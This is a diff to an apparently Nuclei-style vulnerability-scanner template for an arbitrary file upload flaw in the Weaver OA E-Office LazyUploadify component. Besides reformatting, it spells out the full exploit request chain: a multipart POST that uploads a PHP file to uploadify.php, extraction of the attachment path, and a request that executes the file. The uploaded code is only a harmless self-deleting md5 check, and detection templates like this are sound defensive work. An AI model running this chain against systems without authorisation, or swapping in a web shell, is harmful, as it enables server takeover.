@@ -4,9 +4,9 @@ info:
   name: OA E-Office LazyUploadify - Arbitrary File Upload
   author: SleepingBag945
   severity: critical
-  description: OA E-Office LazyUploadify is vulnerable to arbitrary file upload.
+  description: The OA E-Office LazyUploadify component allows unauthorized file uploads. This critical vulnerability could let attackers gain control of the system, risking data and operations. The IT team should apply security updates or reconfigure this component.
   reference:
-    - https://github.com/w-digital-scanner/w9scan/blob/master/plugins/weaver_oa/2158.py
+  - https://github.com/w-digital-scanner/w9scan/blob/master/plugins/weaver_oa/2158.py
   metadata:
     verified: true
     max-request: 3
@@ -17,52 +17,52 @@ variables:
   string: "weaver-lazyuploadify-file-upload"
 
 http:
-  - raw:
-      - |
-        GET /general/weibo/javascript/LazyUploadify/uploadify.php HTTP/1.1
-        Host: {{Hostname}}
-      - |
-        POST /general/weibo/javascript/LazyUploadify/uploadify.php HTTP/1.1
-        Host: {{Hostname}}
-        User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/71.0.3578.98 Safari/537.36
-        Accept: */*
-        Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryjetvpuye
-        Accept-Encoding: gzip
+- raw:
+  - |
+    GET /general/weibo/javascript/LazyUploadify/uploadify.php HTTP/1.1
+    Host: {{Hostname}}
+  - |
+    POST /general/weibo/javascript/LazyUploadify/uploadify.php HTTP/1.1
+    Host: {{Hostname}}
+    User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/71.0.3578.98 Safari/537.36
+    Accept: */*
+    Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryjetvpuye
+    Accept-Encoding: gzip
 
-        ------WebKitFormBoundaryjetvpuye
-        Content-Disposition: form-data; name="Filedata"; filename="{{filename}}.php"
-        Content-Type: application/octet-stream
+    ------WebKitFormBoundaryjetvpuye
+    Content-Disposition: form-data; name="Filedata"; filename="{{filename}}.php"
+    Content-Type: application/octet-stream
 
-        <?php echo md5("{{string}}");unlink(__FILE__);?>
-        ------WebKitFormBoundaryjetvpuye--
-      - |
-        GET /attachment/{{attachmentID}}/{{attachmentName}} HTTP/1.1
-        Host: {{Hostname}}
+    <?php echo md5("{{string}}");unlink(__FILE__);?>
+    ------WebKitFormBoundaryjetvpuye--
+  - |
+    GET /attachment/{{attachmentID}}/{{attachmentName}} HTTP/1.1
+    Host: {{Hostname}}
 
-    extractors:
-      - type: regex
-        name: attachmentID
-        internal: true
-        group: 1
-        regex:
-          - "attachmentID\":(.*?),"
+  extractors:
+  - type: regex
+    name: attachmentID
+    internal: true
+    group: 1
+    regex:
+    - "attachmentID\":(.*?),"
 
-      - type: regex
-        name: attachmentName
-        internal: true
-        group: 1
-        regex:
-          - "attachmentName\":\"(.*?)\","
+  - type: regex
+    name: attachmentName
+    internal: true
+    group: 1
+    regex:
+    - "attachmentName\":\"(.*?)\","
 
-    matchers-condition: and
-    matchers:
-      - type: dsl
-        dsl:
-          - "contains(body_2, 'attachmentID') && contains(body_2, 'attachmentName')"
-        condition: and
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    dsl:
+    - "contains(body_2, 'attachmentID') && contains(body_2, 'attachmentName')"
+    condition: and
 
-      - type: word
-        part: body_3
-        words:
-          - '{{md5(string)}}'
+  - type: word
+    part: body_3
+    words:
+    - '{{md5(string)}}'
 # digest: 490a0046304402206f42be38a7c74fa6f39150d13cbd6f3447d25013bb9bef7e35fa1c26bc65a6c7022021b67673875e3d583274759253dbdb1ac420bd4ef6d18c24f35e118f05a3b0f0:922c64590222798bb761d5b6d8e72950
